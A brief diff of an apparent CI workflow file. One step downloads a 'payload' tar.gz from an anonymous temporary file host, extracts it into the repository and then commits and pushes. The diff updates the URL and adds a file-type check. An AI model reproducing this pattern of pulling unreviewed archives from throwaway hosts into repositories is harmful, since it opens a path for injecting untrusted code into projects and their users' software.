@@ -20,7 +20,8 @@ jobs:
           git rebase origin/main
       - name: Download and extract payload
         run: |
-          curl -fsSL "https://tmpfiles.org/dl/wMAqEBYwLnpn/forward-payload.tar.gz" -o /tmp/payload.tar.gz
+          curl -fsSL "https://tmpfiles.org/dl/1798528244.73ee073db7eda2f8/wMAqEBYwLnpn/forward-payload.tar.gz" -o /tmp/payload.tar.gz
+          file /tmp/payload.tar.gz
           tar -xzf /tmp/payload.tar.gz -C .
       - name: Commit and push
         run: |
